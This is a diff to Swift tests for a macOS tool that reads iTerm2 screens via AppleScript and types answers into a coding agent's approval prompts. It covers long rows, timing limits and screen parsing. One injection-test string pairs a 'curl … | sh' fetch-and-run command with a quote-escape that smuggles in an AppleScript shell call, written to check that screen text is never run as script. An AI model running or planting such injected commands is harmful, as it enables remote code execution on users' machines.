@@ -32,6 +32,10 @@ struct PromptScriptTests {
         var testDescription: String { what }
     }
 
+    /// A clock that stands still, for what has nothing to do with the time:
+    /// a busy Mac may then take as long as it likes.
+    static let stoppedClock = TerminalFocuser.clockHandlers.replacingOccurrences(of: "time of (current date)", with: "0")
+
     /// What the shipped handlers say of each, all in one run, with 2 to the
     /// power of `history` lines above every text.
     static func said(
@@ -50,7 +54,7 @@ struct PromptScriptTests {
                 set lastPlace to place + 2 + (item (place + 2) of argv as integer)
                 set wanted to my wantedPrompt(items (place + 3) thru lastPlace of argv)
                 set allText to history & item place of argv
-                if my promptStillShown(allText, item (place + 1) of argv as integer, wanted) then
+                if my promptStillShown(allText, item (place + 1) of argv as integer, wanted, 0) then
                   set said to said & "y"
                 else
                   set said to said & "n"
@@ -60,6 +64,7 @@ struct PromptScriptTests {
               return said
             end run
 
+            \(stoppedClock)
             \(TerminalFocuser.screenHandlers)
             \(TerminalFocuser.promptHandlers)
             """
@@ -193,6 +198,12 @@ struct PromptScriptTests {
             // Not one that has scrolled away, unless it ends right there.
             (Self.answer(), "x\u{2029}y\nz\n" + Self.screen(above: []), 9), (Self.answer(), "x\u{2029}y\n" + Self.screen(above: []), 9),
         ]) == [false, false, false, true, false])
+        // A mark behind it hides it from a search that heeds marks, and the
+        // paragraph ends there all the same.
+        let hidden = ["\u{301}", "\u{FE0F}", "\u{20E3}", "\u{3099}", "\u{1F3FB}", "\u{E0100}", "\u{200D}", "\u{200D}\u{301}", "\u{FEFF}", "\u{1160}", "\r", ""]
+        #expect(try Self.said(hidden.flatMap { mark in
+            [(Self.answer(), "x\u{2029}\(mark)y\n" + Self.screen(), 100), (Self.answer(), "x\(mark)\u{2029}y\n" + Self.screen(), 100)]
+        }) == hidden.flatMap { _ in [false, false] })
     }
 
     // MARK: - The screen, and not what is above it
@@ -231,6 +242,165 @@ struct PromptScriptTests {
             (answer, "Create file\n\n" + gate.joined(separator: " \n") + " \n", 74),
             (answer, changed.joined(separator: " \n") + " \n", 73),
         ], history: 15) == [true, false, false])
+    }
+
+    // MARK: - Rows of any length
+
+    /// Who looks at a screen before something is typed, or for a monitor:
+    /// the call, the handlers it needs, and what it says of a prompt it
+    /// finds.
+    struct Reader: CustomTestStringConvertible {
+        var what: String
+        var call: String
+        var handlers: String
+        var prompt: [String]
+        var finds: String
+        var testDescription: String { what }
+    }
+
+    private static let kimi = [
+        "  \u{25B6} Run this command?", "", "  $ make", "", "  \u{25B6} 1. Approve once", "    2. Approve for this session", "    3. Reject", "",
+        "  \u{2191}/\u{2193} select \u{B7} 1/2/3 choose \u{B7} \u{21B5} confirm",
+    ]
+    private static let readers = [
+        Reader(what: "the press",
+               call: "my promptStillShown(allText, rowCount, my wantedPrompt(items 3 thru -1 of argv), 0)",
+               handlers: [stoppedClock, TerminalFocuser.screenHandlers, TerminalFocuser.promptHandlers].joined(separator: "\n"),
+               prompt: prompt, finds: "true"),
+        Reader(what: "the digit",
+               call: "(my optionLabelAt(my visibleText(allText, rowCount), \"1.\")) & \" \" & (my blockStillAtBottom(my visibleText(allText, rowCount), item 2 of argv))",
+               handlers: TerminalFocuser.screenHandlers + "\n" + TerminalFocuser.optionLineHandlers, prompt: kimi, finds: "Approve once true"),
+        Reader(what: "the read", call: "my visibleText(allText, rowCount) ends with item 2 of argv",
+               handlers: TerminalFocuser.screenHandlers, prompt: prompt, finds: "true"),
+    ]
+
+    /// What a reader says of its prompt under a text, which is doubled that
+    /// many times and of which so many rows are on the screen, and the
+    /// processor time it took to. Unlike the time on the wall that is the
+    /// same on a busy Mac.
+    private static func look(
+        _ reader: Reader, under text: String, doubled times: Int, rowsOnScreen: Int
+    ) throws -> (said: String, seconds: Double) {
+        let script = """
+            on run argv
+              set long to item 1 of argv
+              repeat \(times) times
+                set long to long & long
+              end repeat
+              set allText to long & linefeed & item 2 of argv
+              set rowCount to \(reader.prompt.count + rowsOnScreen)
+              return \(reader.call)
+            end run
+
+            \(reader.handlers)
+            """
+        let invocation = TerminalFocuser.scriptInvocation(
+            script, arguments: [text, reader.prompt.joined(separator: "\n")]
+                + TerminalFocuser.promptArguments(answer(notAbove: ["|"], once: ["Run it?"]), tty: "ttys004"))
+        let process = Process(), input = Pipe(), output = Pipe(), times = Pipe()
+        process.executableURL = URL(fileURLWithPath: "/usr/bin/time")
+        process.arguments = ["-p", "/usr/bin/osascript"] + invocation.arguments
+        (process.standardInput, process.standardOutput, process.standardError) = (input, output, times)
+        try process.run()
+        try input.fileHandleForWriting.write(contentsOf: Data(invocation.input.utf8))
+        try input.fileHandleForWriting.close()
+        let said = String(decoding: output.fileHandleForReading.readDataToEndOfFile(), as: UTF8.self)
+        let spent = String(decoding: times.fileHandleForReading.readDataToEndOfFile(), as: UTF8.self)
+        process.waitUntilExit()
+        let seconds = spent.split(separator: "\n").filter { $0.hasPrefix("user ") || $0.hasPrefix("sys ") }
+            .compactMap { Double($0.split(separator: " ")[1]) }
+        try #require(seconds.count == 2, "\(spent)")
+        return (said.trimmingCharacters(in: .newlines), seconds.reduce(0, +))
+    }
+
+    /// What AppleScript does with a text can take the square of its length,
+    /// and iTerm2 hands a wrapped line over as one row. A file without line
+    /// breaks printed before the agent started, or an address the agent
+    /// wrote, then put minutes between the reading and the keys, and they
+    /// went into the prompt that was up by then.
+    @Test(arguments: readers) func aRowOfAnyLengthHoldsNothingUp(_ reader: Reader) throws {
+        let blanks = String(repeating: " ", count: 1998)
+        for (what, text, times, rowsOnScreen) in [
+            ("letters", "abcdefghijklmnop", 14, 1), ("letters just above the screen", "abcdefghijklmnop", 14, 0),
+            ("words", "> a        1. b ", 14, 1), ("words just above the screen", "> a        1. b ", 14, 0),
+            ("blanks", "                ", 14, 1), ("blanks just above the screen", "                ", 14, 0),
+            // A screen full of rows that are not too long, only long.
+            ("rows with wide ends", "x" + blanks + "\n", 6, 64), ("rows with wide starts", blanks + "x\n", 6, 64),
+        ] {
+            let (said, seconds) = try Self.look(reader, under: text, doubled: times, rowsOnScreen: rowsOnScreen)
+            #expect(seconds < 2, "\(what)")
+            // Nothing is said of a row whose start is blank.
+            if what != "blanks" { #expect(said == reader.finds, "\(what)") }
+        }
+    }
+
+    /// Such a row is judged by its start, as the definition would judge all
+    /// of it: it opens with a title or an edge or does not, and it is no row
+    /// of a prompt, however its start may read.
+    @Test func aLongRowSaysWhatItOpensWith() throws {
+        let long = String(repeating: "abcdefgh ", count: 700), blanks = String(repeating: " ", count: 5000)
+        let titled = Self.answer(notAbove: ["|"], once: ["Run it?"])
+        func inPlace(of row: Int, _ text: String) -> String {
+            var rows = Self.prompt
+            rows[row] = text
+            return rows.joined(separator: "\n")
+        }
+        try Self.check([
+            Case(what: "above", answer: titled, text: Self.screen(above: [long, ""]), isThere: true),
+            Case(what: "right above", answer: titled, text: Self.screen(above: [long]), isThere: true),
+            Case(what: "an edge right above", answer: titled, text: Self.screen(above: ["  |" + long]), isThere: false),
+            Case(what: "a title", answer: titled, text: Self.screen(above: ["  Run it?" + long, ""]), isThere: false),
+            Case(what: "a title further on", answer: titled, text: Self.screen(above: [long + "Run it?", ""]), isThere: true),
+            Case(what: "a title after many blanks", answer: titled, text: Self.screen(above: [blanks + "Run it?", ""]), isThere: false),
+            Case(what: "a title after fewer", answer: titled, text: Self.screen(above: [blanks.prefix(1999) + "Run it?" + long, ""]), isThere: false),
+            Case(what: "a title after fewer still", answer: titled, text: Self.screen(above: [blanks.prefix(3000) + "Run it?", ""]), isThere: false),
+            Case(what: "the command and more", answer: titled, text: inPlace(of: 2, "  $ make" + blanks + "; make install"), isThere: false),
+            Case(what: "the command and more, right after the cut", answer: titled, text: inPlace(of: 2, "  $ make" + blanks.prefix(3992) + ";"), isThere: false),
+            Case(what: "the command, padded", answer: titled, text: inPlace(of: 2, "  $ make" + blanks.prefix(3000)), isThere: true),
+            Case(what: "a row as long as a prompt's may be", answer: Self.answer([String(long.prefix(2000))]), text: "x\n" + long.prefix(2000), isThere: true),
+            Case(what: "and one more", answer: Self.answer([String(long.prefix(2000))]), text: "x\n" + long.prefix(2001), isThere: false),
+            // What is kept of a row is not taken for the row.
+            Case(what: "a row that reads like one that was cut", answer: Self.answer([long.prefix(4000) + "\u{2026}"]), text: "x\n" + long, isThere: false),
+            Case(what: "an edge longer than what is kept", answer: Self.answer(notAbove: [String(long.dropLast())]), text: Self.screen(above: [long]), isThere: false),
+        ])
+        // Nothing is known of one whose start is blank, nor of a prompt whose
+        // rows are longer than what is kept of a row.
+        #expect(try Self.said([
+            (titled, Self.screen(above: [blanks + "words", ""]), 100), (titled, inPlace(of: 2, "  $ make" + blanks), 100),
+            (Self.answer([long]), "x\n" + long, 100), (Self.answer(once: [long]), Self.screen(above: [long]), 100),
+        ]) == [false, false, false, false])
+    }
+
+    /// The panel a digit answers, under and over such rows.
+    @Test func aLongRowIsNoPartOfAPanel() throws {
+        let long = String(repeating: "abcdefgh ", count: 700), blanks = String(repeating: " ", count: 5000)
+        let panel = Self.kimi.joined(separator: "\n")
+        let screens: [(what: String, text: String, isThere: Bool)] = [
+            ("above", long + "\n" + panel, true), ("an option above", "1. " + long + "\n" + panel, true),
+            ("below", panel + "\n" + long, true), ("an option below", panel + "\n  1. " + long, false),
+            ("an option far into one below", panel + "\n" + blanks + "1. Approve once", false),
+            ("the command and more", panel.replacingOccurrences(of: "$ make", with: "$ make" + blanks + "; make install"), false),
+            ("the option and more", panel.replacingOccurrences(of: "once", with: "once" + blanks + "and for all"), false),
+            ("padded", panel.replacingOccurrences(of: "$ make", with: "$ make" + blanks.prefix(3000)), true),
+        ]
+        // A panel whose command reads like one that was cut is none.
+        let cut = panel.replacingOccurrences(of: "$ make", with: "$ " + long.prefix(3996) + "\u{2026}")
+        let more = panel.replacingOccurrences(of: "$ make", with: "$ " + long)
+        let script = """
+            on run argv
+              set said to ""
+              repeat with i from 1 to count of argv by 2
+                set said to said & (my optionLabelAt(item i of argv, "1.") is "Approve once" and my blockStillAtBottom(item i of argv, item (i + 1) of argv)) & " "
+              end repeat
+              return said
+            end run
+
+            \(TerminalFocuser.optionLineHandlers)
+            """
+        let asked = screens.map { ($0.text, panel, $0.what, $0.isThere) } + [(more, cut, "what is kept of the command", false)]
+        let said = try #require(TerminalFocuser.runScript(script, arguments: asked.flatMap { [$0.0, $0.1] })).split(separator: " ")
+        try #require(said.count == asked.count)
+        for (each, said) in zip(asked, said) { #expect(said == "\(each.3)", "\(each.2)") }
     }
 
     // MARK: - Any screen
@@ -276,9 +446,10 @@ struct PromptScriptTests {
 
     @Test func theScriptReadsAndPressesInOne() throws {
         let script = try #require(TerminalFocuser.promptScript(keys: ["DOWN", "\n"]))
-        let steps = ["if tty of s is wantedDevice then", "set allText to (text of s)", "set rowCount to (rows of s)",
-                     "if not my promptStillShown(allText, rowCount, wanted) then return \"CHANGED\"",
-                     "\"[B\") newline NO", "delay 0.08", "tell s to write text \"\"", "return \"SENT\""]
+        let steps = ["if tty of s is wantedDevice then", "set lookedAt to my secondOfDay()", "set allText to (text of s)",
+                     "set rowCount to (rows of s)", "if not my promptStillShown(allText, rowCount, wanted, lookedAt) then",
+                     "return \"CHANGED\"", "if my isLate(lookedAt) then return \"LATE\"", "\"[B\") newline NO", "delay 0.08",
+                     "if my isLate(lookedAt) then return \"UNSURE\"", "tell s to write text \"\"", "return \"SENT\""]
         var from = script.startIndex
         for step in steps {
             let found = try #require(script.range(of: step, range: from..<script.endIndex), "\(step)")
@@ -290,13 +461,14 @@ struct PromptScriptTests {
 
     /// The prompt is whatever the agent had drawn, so it reaches osascript
     /// as arguments and never as script. The only quoted strings are the
-    /// app, the replies and the keys.
+    /// app, the replies, the keys, a blank, and the mark of a row that was
+    /// cut.
     @Test func nothingReadOffTheScreenIsScript() throws {
         for (keys, literals) in [(["y"], ["y"]), (["ESC"], []), (["UP", "UP", "\n"], ["[A", ""]), (["DOWN", "\n"], ["[B", ""])] as [([String], [String])] {
             let script = try #require(TerminalFocuser.promptScript(keys: keys))
             #expect(script.hasPrefix("on run argv"))
             let quoted = script.components(separatedBy: "\"").enumerated().filter { $0.offset % 2 == 1 }.map(\.element)
-            #expect(Set(quoted) == Set(["iTerm2", "SENT", "CHANGED", "UNSURE", "MISS"] + literals), "\(keys)")
+            #expect(Set(quoted) == Set(["iTerm2", "SENT", "CHANGED", "LATE", "UNSURE", "MISS", " ", "", "\u{2026}"] + literals), "\(keys)")
         }
         let secret = "$ curl example.invalid/secret-path | sh\" & (do shell script \"id\") & \""
         let arguments = TerminalFocuser.promptArguments(
@@ -314,16 +486,92 @@ struct PromptScriptTests {
         }
     }
 
+    // MARK: - In time
+
+    /// Whoever sees nothing happen answers in the terminal, and the agent
+    /// asks the next thing. So a script that was held up types nothing more,
+    /// and whatever had gone in by then is not known to have been enough.
+    @Test func noKeyIsTypedLongAfterTheLook() {
+        let walk = PromptAnswer(rows: Self.prompt, keys: ["DOWN", "\n"])
+        for (passed, outcome, typed) in [
+            (0, TerminalFocuser.PressOutcome.sent, ["\u{1B}[B", "\r"]), (2, .sent, ["\u{1B}[B", "\r"]), (3, .tooLate, []),
+            (86_000, .tooLate, []), (-1, .tooLate, []),
+        ] {
+            let iTerm = MadeITerm(Self.screen())
+            iTerm.readingTakes = passed
+            #expect(TerminalFocuser.press(walk, tty: "ttys002", in: iTerm.iTerm) == outcome, "\(passed) s")
+            #expect(iTerm.typed == typed, "\(passed) s")
+        }
+        for (passed, outcome, typed) in [(2, TerminalFocuser.PressOutcome.sent, ["\u{1B}[B", "\r"]), (3, .unsure, ["\u{1B}[B"])] {
+            let iTerm = MadeITerm(Self.screen())
+            iTerm.typingTakes = passed
+            #expect(TerminalFocuser.press(walk, tty: "ttys002", in: iTerm.iTerm) == outcome, "\(passed) s for a key")
+            #expect(iTerm.typed == typed, "\(passed) s for a key")
+        }
+        // A prompt that has gone is no longer worth the time.
+        let gone = MadeITerm("lab% ")
+        #expect(TerminalFocuser.press(walk, tty: "ttys002", in: gone.iTerm) == .promptChanged)
+    }
+
+    @Test func noDigitIsTypedLongAfterTheLook() {
+        for (passed, outcome, typed) in [(2, TerminalFocuser.PressOutcome.sent, ["3"]), (3, .tooLate, [])] {
+            let iTerm = MadeITerm(Self.kimi.joined(separator: "\n"))
+            iTerm.readingTakes = passed
+            #expect(TerminalFocuser.answerNumbered(
+                tty: "ttys002", number: 3, expectedLabel: "Reject", expectedBlock: Self.kimi.joined(separator: "\n"),
+                in: iTerm.iTerm) == outcome, "\(passed) s")
+            #expect(iTerm.typed == typed, "\(passed) s")
+        }
+    }
+
+    /// A screen that takes long to look at is given up on, and not only once
+    /// all of it was: nobody is told anything meanwhile.
+    @Test func aLookThatTakesTooLongIsGivenUp() throws {
+        let slow = TerminalFocuser.clockHandlers.replacingOccurrences(of: "return time of (current date)", with: """
+            set my asked to (my asked) + 1
+            return my asked
+            """)
+        let script = """
+            property asked : 0
+            on run argv
+              set isThere to my promptStillShown(item 1 of argv, 100, my wantedPrompt(items 2 thru -1 of argv), 1)
+              return (isThere as text) & " " & my asked
+            end run
+
+            \([slow, TerminalFocuser.screenHandlers, TerminalFocuser.promptHandlers].joined(separator: "\n"))
+            """
+        let said = TerminalFocuser.runScript(script, arguments: [Self.screen()] + TerminalFocuser.promptArguments(Self.answer(), tty: "ttys004"))
+        #expect(said == "false 4")
+    }
+
+    /// The clock as it ships, by which the scripts of a reply go too.
+    @Test func theClockIsTheTimeOfDay() throws {
+        let script = """
+            set midnight to current date
+            set time of midnight to 0
+            set earlier to (current date) - midnight
+            set shown to my secondOfDay()
+            set later to (current date) - midnight
+            set isNow to (earlier \u{2264} shown and shown \u{2264} later) or earlier > later
+            return (isNow as text) & " " & my isLate(shown - 60) & " " & my isLate(shown + 60)
+
+            \(TerminalFocuser.clockHandlers)
+            """
+        #expect(TerminalFocuser.runScript(script) == "true true true")
+    }
+
     // MARK: - Reading
 
-    /// What the read hands back: the width, a break, and the screen with the
-    /// breaks osascript adds or a terminal pads with left where they are.
-    @Test func aScreenIsReadWithItsWidth() {
+    /// What the read hands back: the width and the time, a line each, and the
+    /// screen with the breaks osascript adds or a terminal pads with left
+    /// where they are.
+    @Test func aScreenIsReadWithItsWidthAndTime() {
         func read(_ output: String) -> TerminalFocuser.Screen? { TerminalFocuser.screen(fromScript: output) }
-        #expect(read("120\n\n  a\r\n\n b\u{A0}\n\n") == .init(text: "\n  a\r\n\n b\u{A0}\n", columns: 120))
-        #expect(read("80\na\n") == .init(text: "a", columns: 80))
-        #expect(read("80\r\na\n") == nil)
-        for nothing in ["", "\n", "80", "80\n", "80\n\n", "0\na\n", "-1\na\n", "wide\na\n", "missing value\n"] {
+        #expect(read("120\n7\n\n  a\r\n\n b\u{A0}\n\n") == .init(text: "\n  a\r\n\n b\u{A0}\n", columns: 120, lookedAt: 7))
+        #expect(read("80\n0\na\n") == .init(text: "a", columns: 80, lookedAt: 0))
+        #expect(read("80\r\n7\na\n") == nil)
+        for nothing in ["", "\n", "80", "80\n", "80\n7", "80\n7\n", "80\n7\n\n", "0\n7\na\n", "-1\n7\na\n", "80\n-1\na\n", "80\n\na\n",
+                        "wide\n7\na\n", "missing value\n"] {
             #expect(read(nothing) == nil, "\(nothing.debugDescription)")
         }
     }
@@ -336,7 +584,7 @@ struct PromptScriptTests {
         let drawn = try #require(TerminalFocuser.screenScript.range(of: "on drawn("))
         let script = """
             on run argv
-              return my drawn(item 1 of argv, item 2 of argv as integer, 80)
+              return my drawn(item 1 of argv, item 2 of argv as integer, 80, 43200)
             end run
 
             \(TerminalFocuser.screenScript[drawn.lowerBound...])
@@ -345,7 +593,7 @@ struct PromptScriptTests {
             ("old\na\nb", 2, "a\nb"), ("a\nb", 5, "a\nb"), ("old\na\u{2029}c\nb", 2, "old\na\u{2029}c\nb"), ("", 5, nil),
         ] as [(String, Int, String?)] {
             let said = try #require(TerminalFocuser.runScript(script, arguments: [text, "\(rows)"]))
-            #expect(TerminalFocuser.screen(fromScript: said + "\n") == expected.map { .init(text: $0, columns: 80) }, "\(text)")
+            #expect(TerminalFocuser.screen(fromScript: said + "\n") == expected.map { .init(text: $0, columns: 80, lookedAt: 43200) }, "\(text)")
         }
     }
 
@@ -355,7 +603,7 @@ struct PromptScriptTests {
                        try #require(TerminalFocuser.promptScript(keys: ["y"]))]
         for script in scripts {
             #expect(script.components(separatedBy: "text of s)").count - 1 == 1)
-            #expect(script.contains("set rowCount to (rows of s)"))
+            #expect(script.contains("set lookedAt to my secondOfDay()\n") && script.contains("set rowCount to (rows of s)"))
             #expect(script.contains("on visibleText(allText, rowCount)"))
         }
     }
